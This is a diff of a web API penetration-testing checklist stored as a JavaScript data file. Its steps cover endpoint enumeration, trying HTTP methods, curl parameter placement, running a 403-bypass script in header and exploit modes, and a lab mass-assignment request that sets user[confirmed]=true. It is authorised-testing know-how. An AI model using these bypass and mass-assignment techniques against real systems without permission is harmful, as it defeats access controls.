@@ -1,22 +1,90 @@
 checklist["web_api_check"] = [
     {
-        chapter: "1. Initial web API checks",
+        chapter: "1. Endpoint & request behaviour",
         checks: [
             {
-                title: "MASS assignment",
-                description: "Check if mass assignment is possible by sending extra parameters in the request body.",
-                code: `# 1. check forms for a mass assignment vulnerability, e.g. by adding an extra parameter in the request body that should not be there
-##### example
-# reference = Offsec box boolean (PG practice)
+                title: "HTTP status codes",
+                description: "Use status codes and error bodies to find existing endpoints and parameters.",
+                code: `# 1. Compare responses of existing vs non-existing endpoints
+# 404 Not Found - worth a closer look when:
 
-# 1A. POST request is send (original request)
+# - the 404 page is custom made (returned by the API instead of the web server)
+# - a 404 with a (JSON) body can reveal the framework or routes
+
+# 405 Method Not Allowed:
+# the endpoint exists: try other methods
+
+# Note: 400/401/403 also mean it exists; a 400 often names the parameter
+`,
+                code_language: bash,
+            },
+            {
+                title: "HTTP methods",
+                description: "Try every HTTP method per endpoint (OWASP API5:2023).",
+                code: `# 1. Send every HTTP method to each discovered API endpoint:
+# GET, POST, PUT, DELETE, PATCH, OPTIONS, HEAD, TRACE
+
+# 2. Compare status and body per method (OPTIONS -> Allow header)
+
+# 3. Look for unexpected behaviour, such as:
+# - Sensitive data in the response
+# - Actions without proper authorization (e.g. PUT/DELETE as anonymous)
+# - Method not allowed (405) on one method but a different error on another`,
+                code_language: bash,
+            },
+            {
+                title: "Parameter placement (URL, body, JSON, header)",
+                description: "Send a parameter via URL, form, JSON and header - APIs often accept more formats.",
+                code: `# 1. Send the parameter in each way and compare the responses
+# 1a. Query string parameter in the URL
+curl -X GET "http://{{RHOST}}/api/v1/users?search=test"
+
+# 1b. Form-encoded parameter in the body
+curl -X POST "http://{{RHOST}}/api/v1/users" -d "search=test"
+
+# 1c. JSON body
+curl -X POST "http://{{RHOST}}/api/v1/users" -H "Content-Type: application/json" -d '{"search": "test"}'
+
+# 1d. Request header
+curl -X GET "http://{{RHOST}}/api/v1/users" -H "search: test"
+`,
+                code_language: bash,
+            },
+        ]
+    },
+    {
+        chapter: "2. Authorization bypass (OWASP API Top 10)",
+        checks: [
+            {
+                title: "403-bypass",
+                description: "Bypass a 403 with header, path and method tricks (4-ZERO-3).",
+                code: `# 1. Run the header-based bypass techniques against the forbidden endpoint (replace /logs). Reference: https://github.com/0xrisec/4-ZERO-3/
+403-bypass.sh -u http://{{RHOST}}/logs --header | tee 403_bypass_output.txt
+
+# 2. If that fails, run all known techniques
+403-bypass.sh -u http://{{RHOST}}/logs --exploit | tee 403_bypass_output.txt
+
+# 3. Look for a different status code or length than the 403
+# > filter on status, e.g.: 400, 200, 403, 404
+# > then filter on length, e.g.:
+cat 403_bypass_output.txt | grep "404" | cut -d "," -f 2 | cut -d ":" -f 2 | sort
+`,
+                code_language: bash,
+            },
+            {
+                title: "Mass assignment",
+                description: "Add fields like role/isAdmin to a request - are they stored? (OWASP API3:2023)",
+                code: `# 1. Which fields does the response return? (confirmed, role, isAdmin)
+# Example (PG 'Boolean'): changing the e-mail returns the full user
+
+# 1a. Original request (change e-mail address)
 POST /settings/email HTTP/1.1
 Host: 192.168.124.231
 .....
 
 _method=patch&authenticity_token=uSUVZh6NUAqbJaLnpURJ_QO1vMvLDZsrb3HggiJDM67WuCnbNqwL-KSykEvODYbbNTGOXdwVHAIJbAK3RdPGAA&user%5Bemail%5D=test%40test.nl&commit=Change%20email
 
-# 1B. returned the following JSON response
+# 1b. JSON response, containing the 'confirmed' field
 {
     "email": "test@test.nl",
     "id": 1,
@@ -26,14 +94,14 @@ _method=patch&authenticity_token=uSUVZh6NUAqbJaLnpURJ_QO1vMvLDZsrb3HggiJDM67WuCn
     "updated_at": "2025-10-27T17:39:41.784Z"
 }
 
-# 2A. try to add an extra parameter that should not be there, based off the JSON response: 'user%5Bconfirmed=true'
+# 2a. Resend with an extra field: user%5Bconfirmed%5D=true
 POST /settings/email HTTP/1.1
 Host: 192.168.124.231
 .....
 
 _method=patch&authenticity_token=uSUVZh6NUAqbJaLnpURJ_QO1vMvLDZsrb3HggiJDM67WuCnbNqwL-KSykEvODYbbNTGOXdwVHAIJbAK3RdPGAA&user%5Bemail%5D=test%40test.nl&commit=Change%20email&user%5Bconfirmed%5D=true
 
-# 2B. if the response shows that the 'confirmed' parameter is now set to true, the application is vulnerable to mass assignment
+# 2b. 'confirmed' is now true: vulnerable to mass assignment
 {
     "email": "test@test.nl",
     "confirmed": true, # < updated value
@@ -41,71 +109,7 @@ _method=patch&authenticity_token=uSUVZh6NUAqbJaLnpURJ_QO1vMvLDZsrb3HggiJDM67WuCn
     "username": "test",
     "created_at": "2025-10-27T17:39:41.784Z",
     "updated_at": "2025-10-27T17:46:57.202Z"
-}                 
-`,
-                code_language: bash,
-            },
-            {
-                title: "HTTP methods",
-                description: "Try multiple HTTP methods on the same API endpoints",
-                code: `# 1. Try multiple HTTP methods on the same API endpoints
-# GET, POST, PUT, DELETE, PATCH, OPTIONS, HEAD, STRACE
-
-# 2. Observe the responses for each method
-
-# 3. Look for unexpected behavior, such as:
-# - Sensitive data exposure
-# - Unauthorized access
-# - Method not allowed errors`,
-                code_language: bash,
-            },
-            {
-                title: "HTTP status codes",
-                description: "Check the behavior of HTTP status codes",
-                code: `# 1. check the output of different HTTP status codes
-##### 404 Not Found #####
-# might be interesting when:
-
-# 1. page is custom made 
-# 2. page does give back an (JSON) body
-
-##### 405 method not allowed #####
-# endpoint exists, but method is not allowed
-
-`,
-                code_language: bash,
-            },
-            {
-                title: "403-bypass",
-                description: "If you have come across a 403 page, try to bypass it.",
-                code: `# 1. try to bypass the 403 page with common bypass techniques (https://github.com/0xrisec/4-ZERO-3/)
-403-bypass.sh -u http://{{RHOST}}/logs --header | tee 403_bypass_output.txt
-
-# 2. or try with all techniques that are known
-403-bypass.sh -u http://{{RHOST}}/logs --exploit | tee 403_bypass_output.txt
-
-# 3. check the output
-# > filter on status, e.g.: 400, 200, 403, 404
-# > then filter on length, e.g.:
-cat 403_bypass_output.txt | grep "404" | cut -d "," -f 2 | cut -d ":" -f 2 | sort
-`,
-                code_language: bash,
-            },
-            {
-                title: "applying parameters",
-                description: "try multiple manner for applying parameters",
-                code: `# 1. try to apply parameters in different ways, utilizing curl:
-# 1A. parameters in the URL
-curl -X GET "http://{{RHOST}}/api/v1/users?search=test"
-
-# 1B. parameters in the body
-curl -X POST "http://{{RHOST}}/api/v1/users" -d "search=test"
-
-# 1C. parameters as json datas
-curl -X POST "http://{{RHOST}}/api/v1/users" -H "Content-Type: application/json" -d '{"search": "test"}'
-
-# 1D. parameters in the header
-curl -X GET "http://{{RHOST}}/api/v1/users" -H "search: test"
+}
 `,
                 code_language: bash,
             },
